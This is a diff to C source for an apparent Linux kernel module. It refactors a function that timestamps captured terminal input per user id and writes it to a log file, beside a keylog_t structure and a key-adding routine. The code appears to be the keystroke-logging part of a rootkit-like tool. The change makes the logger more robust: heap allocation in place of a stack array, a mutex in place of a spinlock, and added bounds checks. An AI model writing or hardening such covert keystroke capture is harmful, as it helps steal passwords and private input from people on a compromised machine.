@@ -9,7 +9,7 @@
 #include "tty.h"
 #include "log.h"
 
-static DEFINE_SPINLOCK(tty_lock);
+static DEFINE_MUTEX(tty_mtx);
 
 struct keylog_t {
 	uid_t uid;
@@ -39,32 +39,41 @@ void kv_tty_write(struct tty_ctx *ctx, uid_t uid, char *buf, ssize_t len)
 {
 	static loff_t offset;
 	struct timespec64 ts;
+	char *ttybuf;
+	size_t bufsz;
+	ssize_t written;
 	long msecs;
-	size_t total;
 
-	// We use a variable-length array (VLA) because the implementation of kernel_write
-	// forces a conversion to a user pointer. If the variable is heap-allocated, the
-	// pointer may be lost.
-	//
-	// VLA generates a warning since we're not in C99, but it's necessary for our use case.
-	//
-	// Allocate +32 bytes, which is enough to hold timestamp + "uid.%d".
-	char ttybuf[len + 32];
+	if (!ctx || !buf || len < 0)
+		return;
 
-	spin_lock(&tty_lock);
+	bufsz = (size_t)len + 64;
+	ttybuf = kmalloc(bufsz, GFP_KERNEL);
+	if (!ttybuf)
+		return;
+
+	mutex_lock(&tty_mtx);
 
 	ktime_get_boottime_ts64(&ts);
 	msecs = ts.tv_nsec / 1000;
 
-	total = snprintf(ttybuf, sizeof(ttybuf), "[%lld.%06ld] uid.%d %s",
-			 (long long)ts.tv_sec, msecs, uid, buf);
+	written = snprintf(ttybuf, bufsz, "[%lld.%06ld] uid.%d %s",
+			   (long long)ts.tv_sec, msecs, uid, buf);
+	if (written < 0)
+		goto unlock;
+
+	if ((size_t)written >= bufsz)
+		written = bufsz - 1;
 
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4, 14, 0)
-	fs_kernel_write_file(ctx->fp, (const void *)ttybuf, total, &offset);
+	fs_kernel_write_file(ctx->fp, (const void *)ttybuf, written, &offset);
 #else
-	fs_kernel_write_file(ctx->fp, (const char *)ttybuf, total, offset);
+	fs_kernel_write_file(ctx->fp, (const char *)ttybuf, written, offset);
 #endif
-	spin_unlock(&tty_lock);
+
+unlock:
+	mutex_unlock(&tty_mtx);
+	kfree(ttybuf);
 }
 
 static int _kv_key_add(struct list_head *head, uid_t uid, char byte, int flags)
